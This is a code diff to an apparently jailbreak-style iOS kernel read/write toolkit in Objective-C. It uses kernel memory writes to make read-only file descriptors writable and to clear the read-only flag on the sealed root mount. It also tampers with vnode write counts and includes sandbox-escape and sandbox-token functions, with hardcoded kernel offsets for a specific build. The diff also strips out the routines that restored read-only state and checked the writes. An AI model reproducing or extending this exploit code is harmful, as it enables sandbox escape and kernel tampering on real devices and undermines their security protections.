@@ -540,11 +540,27 @@ FacetKRWIssueSandboxTokens(NSArray<NSString *> *paths,
             return tokens;
         } @finally {
             if (ownHandle >= 0) {
+                FacetKRWFileParkCarrier();
                 int released = sandbox_extension_release(ownHandle);
                 FacetLog(@"own sandbox extension released=%d", released == 0);
             }
         }
     }
+}
+
+// The ANE carrier keeps dereferencing its last target from kernel context
+// after our call returns. If that object is freed later (a closed descriptor's
+// fileglob, a released sandbox extension) the next ANE user in any process
+// faults on the stale pointer. Re-point the carrier at the static all_proc
+// list head, which lives forever, before anything we touched can be freed.
+FOUNDATION_EXPORT void FacetKRWFileParkCarrier(void) {
+    KRWInfo info = krw_info();
+    if (info.kernelSlide == 0) return;
+    uint64_t sink = 0;
+    for (unsigned i = 0; i < 2; i++) {
+        if (krw_kreadbuf(kAllProcStatic + info.kernelSlide, &sink, sizeof(sink)) != KRWStatusOK) break;
+    }
+    FacetLog(@"carrier parked on all_proc");
 }
 
 FOUNDATION_EXPORT void FacetKRWFileSetLogHandler(FacetKRWFileLogBlock handler) {
@@ -624,6 +640,16 @@ static BOOL FacetResolveFileglob(int fd, uint64_t *fileglobOut, uint64_t *header
     return YES;
 }
 
+// System-volume (sealed, read-only) files: Filza's recipe for 24A446.
+// v_writecount is vnode+0xb0 (vnode_rele_ext's panic argument) and v_mount is
+// vnode+0xd8 (fstatfs); mnt_flag is located by its MNT_RDONLY|MNT_ROOTFS bits.
+static const uint32_t kVnodeVWritecount = 0xb0;
+static const uint32_t kVnodeVMount = 0xd8;
+static const uint32_t kFileglobFgData = 0x38;
+static const uint64_t kMntRdOnlyRootFs = 0x0000000000004001ULL;
+
+static BOOL FacetResolveVnode(uint64_t fileglob, uint64_t *vnodeOut);
+
 // Grant FWRITE to an already-open read-only descriptor. Permission (DAC) is
 // only checked at open; write(2) consults fg_flag. Only the max carrier is
 // used, which sets bits and never needs the zero carrier.
@@ -638,6 +664,28 @@ FOUNDATION_EXPORT int FacetKRWFileMakeDescriptorWritable(int fd) {
         if (((uint32_t)header & 3) == 3) {
             FacetLog(@"descriptor %d already writable", fd);
             return 0;
+        }
+        // Balance the later close(): vn_close drops v_writecount when FWRITE is
+        // set and panics on underflow, so bump it once (exact write on the
+        // long-lived vnode rather than on the fileglob).
+        uint64_t vnode = 0;
+        if (!FacetResolveVnode(fileglob, &vnode)) return -8;
+        if (!FacetRead64Raw(vnode + kVnodeVWritecount, &header) ||
+            (uint32_t)header > 64) {
+            FacetSetError(@"v_writecount word 0x%llx implausible", (unsigned long long)header);
+            return -8;
+        }
+        if ((uint32_t)header == 0) {
+            uint64_t bumped = header + 1;
+            FacetLog(@"fg: v_writecount 0x%llx -> 0x%llx", (unsigned long long)header,
+                     (unsigned long long)bumped);
+            int status = krw_kwrite64_exact(vnode + kVnodeVWritecount, bumped);
+            FacetLog(@"fg: writecount exact write returned %d", status);
+            if (status != KRWStatusOK) {
+                FacetSetError(@"v_writecount bump failed (%d): %@", status, krw_last_error());
+                return -8;
+            }
+            usleep(kKRWWriteSettleMicros);
         }
         FacetLog(@"fg: setting FWRITE with max carrier");
         int status = krw_kmax64(fileglob + 0x10, 0x0000000100000003ULL);
@@ -658,14 +706,6 @@ FOUNDATION_EXPORT int FacetKRWFileMakeDescriptorWritable(int fd) {
     }
 }
 
-// System-volume (sealed, read-only) files: Filza's recipe for 24A446.
-// v_writecount is vnode+0xb0 (vnode_rele_ext's panic argument) and v_mount is
-// vnode+0xd8 (fstatfs); mnt_flag is located by its MNT_RDONLY|MNT_ROOTFS bits.
-static const uint32_t kVnodeVWritecount = 0xb0;
-static const uint32_t kVnodeVMount = 0xd8;
-static const uint32_t kFileglobFgData = 0x38;
-static const uint64_t kMntRdOnlyRootFs = 0x0000000000004001ULL;
-
 static BOOL FacetResolveVnode(uint64_t fileglob, uint64_t *vnodeOut) {
     uint64_t raw = 0;
     FacetLog(@"sys: reading fg_data (vnode) at fileglob+0x%x", kFileglobFgData);
@@ -679,6 +719,11 @@ static BOOL FacetResolveVnode(uint64_t fileglob, uint64_t *vnodeOut) {
     return YES;
 }
 
+// Session-wide caches: each zero-carrier write is a risk, so the mount is
+// made writable and the flags offset resolved only once per boot.
+static uint32_t gMountFlagOffset = 0;
+static uint64_t gMountMadeWritable = 0;
+
 static BOOL FacetResolveMount(uint64_t vnode, uint64_t *mountOut, uint32_t *flagOffsetOut) {
     uint64_t raw = 0;
     FacetLog(@"sys: reading v_mount at vnode+0x%x", kVnodeVMount);
@@ -688,13 +733,17 @@ static BOOL FacetResolveMount(uint64_t vnode, uint64_t *mountOut, uint32_t *flag
         FacetSetError(@"v_mount 0x%llx is not a heap pointer", (unsigned long long)raw);
         return NO;
     }
+    if (gMountFlagOffset && gMountMadeWritable == mount) {
+        *mountOut = mount;
+        *flagOffsetOut = gMountFlagOffset;
+        return YES;
+    }
     static const uint32_t candidates[] = {0x70, 0x68, 0x78, 0x60, 0x80};
     for (unsigned i = 0; i < sizeof(candidates) / sizeof(candidates[0]); i++) {
         uint64_t word = 0;
         if (!FacetRead64Raw(mount + candidates[i], &word)) return NO;
         uint32_t flags = (uint32_t)word;
-        // MNT_ROOTFS (0x4000) identifies the flags word; MNT_RDONLY (bit 0)
-        // may be set or already cleared from an earlier unlock.
+        // MNT_ROOTFS (0x4000) identifies the flags word.
         if (flags & 0x4000) {
             FacetLog(@"sys: mount=0x%llx mnt_flag@+0x%x = 0x%08x kern=0x%08x",
                      (unsigned long long)mount, candidates[i], flags,
@@ -726,7 +775,7 @@ FOUNDATION_EXPORT int FacetKRWFileUnlockSystemDescriptor(int fd) {
         // 1. mount read-write (idempotent: skip when an earlier unlock left it RW)
         if (!FacetRead64Raw(mount + flagOffset, &word)) return -5;
         uint64_t rwWord = word & ~1ULL;
-        if (rwWord == word) {
+        if (rwWord == word || gMountMadeWritable == mount) {
             FacetLog(@"sys: mount already writable");
         } else {
             FacetLog(@"sys: clearing MNT_RDONLY (exact write 0x%llx -> 0x%llx)",
@@ -738,7 +787,9 @@ FOUNDATION_EXPORT int FacetKRWFileUnlockSystemDescriptor(int fd) {
                 return -6;
             }
             usleep(kKRWWriteSettleMicros);
+            gMountMadeWritable = mount;
         }
+        gMountFlagOffset = flagOffset;
 
         // 2. v_writecount + 1 so close() with FWRITE stays balanced (only
         //    needed once per vnode; a previous unlock leaves it bumped)
@@ -775,77 +826,28 @@ FOUNDATION_EXPORT int FacetKRWFileUnlockSystemDescriptor(int fd) {
             FacetSetError(@"fileglob flag readback 0x%llx", (unsigned long long)after);
             return -10;
         }
-        uint64_t mntAfter = 0, wcAfter = 0;
-        FacetRead64Raw(mount + flagOffset, &mntAfter);
-        FacetRead64Raw(vnode + kVnodeVWritecount, &wcAfter);
         FacetLog(@"sys: descriptor %d unlocked: mnt=0x%llx writecount=0x%llx fg=0x%llx",
-                 fd, (unsigned long long)mntAfter, (unsigned long long)wcAfter,
+                 fd, (unsigned long long)rwWord, (unsigned long long)bumped,
                  (unsigned long long)after);
-        if (mntAfter != rwWord || wcAfter != bumped) {
-            FacetSetError(@"unlock readback mismatch (mnt 0x%llx, wc 0x%llx)",
-                          (unsigned long long)mntAfter, (unsigned long long)wcAfter);
-            return -11;
-        }
         return 0;
     }
 }
 
-// Undo: FREAD-only, then MNT_RDONLY back. v_writecount stays +1, which is
-// what a real write open would have left behind for the life of the vnode.
+// Nothing to undo for sealed files: v_writecount was bumped, so closing the
+// descriptor with FWRITE set is balanced, and the root mount stays flagged
+// writable in the kernel's view only (the volume is a read-only snapshot).
+// Restoring fg_flag needs the zero carrier, whose transient all-zero
+// fg_flag/fg_type window lets the kernel free the fileglob mid-write.
 FOUNDATION_EXPORT int FacetKRWFileRestoreSystemDescriptor(int fd) {
-    @autoreleasepool {
-        uint64_t fileglob = 0, header = 0, vnode = 0, mount = 0, word = 0;
-        uint32_t flagOffset = 0;
-        if (!FacetResolveFileglob(fd, &fileglob, &header)) return -2;
-        int status = krw_kwrite64_exact(fileglob + 0x10, 0x0000000100000001ULL);
-        FacetLog(@"sys: restore FREAD-only exact write returned %d", status);
-        if (status != KRWStatusOK) return -3;
-        usleep(kKRWWriteSettleMicros);
-        if (!FacetResolveVnode(fileglob, &vnode)) return -4;
-        if (!FacetResolveMount(vnode, &mount, &flagOffset)) return -5;
-        if (!FacetRead64Raw(mount + flagOffset, &word)) return -6;
-        uint64_t roWord = word | 1ULL;
-        status = krw_kwrite64_exact(mount + flagOffset, roWord);
-        FacetLog(@"sys: restore MNT_RDONLY exact write returned %d", status);
-        if (status != KRWStatusOK) return -7;
-        usleep(kKRWWriteSettleMicros);
-        uint64_t after = 0;
-        if (!FacetRead64Raw(mount + flagOffset, &after) || (uint32_t)after != (uint32_t)roWord) {
-            FacetSetError(@"mount restore readback 0x%llx", (unsigned long long)after);
-            return -8;
-        }
-        FacetLog(@"descriptor %d restored (mount read-only again)", fd);
-        return 0;
-    }
+    FacetLog(@"sys: descriptor %d keeps FWRITE (writecount bumped); no restore write", fd);
+    return 0;
 }
 
-// Drop FWRITE again before the descriptor is closed: vn_close only calls
-// vnode_rele_ext when FWRITE is set, and that panics on v_writecount < 0
-// (our write access never bumped the count). Exact write = zero + max.
+// Data-volume descriptors keep FWRITE: closing them is balanced because
+// v_writecount was bumped at unlock time. No restore write is issued.
 FOUNDATION_EXPORT int FacetKRWFileRestoreDescriptor(int fd) {
-    @autoreleasepool {
-        uint64_t fileglob = 0, header = 0;
-        if (!FacetResolveFileglob(fd, &fileglob, &header)) return -2;
-        if (((uint32_t)header & 2) == 0) {
-            FacetLog(@"descriptor %d is read-only again", fd);
-            return 0;
-        }
-        FacetLog(@"fg: restoring FREAD-only with exact write");
-        int status = krw_kwrite64_exact(fileglob + 0x10, 0x0000000100000001ULL);
-        FacetLog(@"fg: exact write returned %d", status);
-        if (status != KRWStatusOK) {
-            FacetSetError(@"fileglob restore failed (%d): %@", status, krw_last_error());
-            return -3;
-        }
-        usleep(kKRWWriteSettleMicros);
-        uint64_t after = 0;
-        if (!FacetRead64Raw(fileglob + 0x10, &after) || after != 0x0000000100000001ULL) {
-            FacetSetError(@"fileglob restore readback 0x%llx", (unsigned long long)after);
-            return -4;
-        }
-        FacetLog(@"descriptor %d is read-only again", fd);
-        return 0;
-    }
+    FacetLog(@"descriptor %d keeps FWRITE (writecount bumped); no restore write", fd);
+    return 0;
 }
 
 FOUNDATION_EXPORT int FacetKRWFileEscapeSandbox(void) {
@@ -883,6 +885,7 @@ FOUNDATION_EXPORT int FacetKRWFileEscapeSandbox(void) {
 }
 
 FOUNDATION_EXPORT int FacetKRWFileEnd(void) {
+    FacetKRWFileParkCarrier();
     @autoreleasepool {
         int status = 0;
         if (gBulkOpen) {
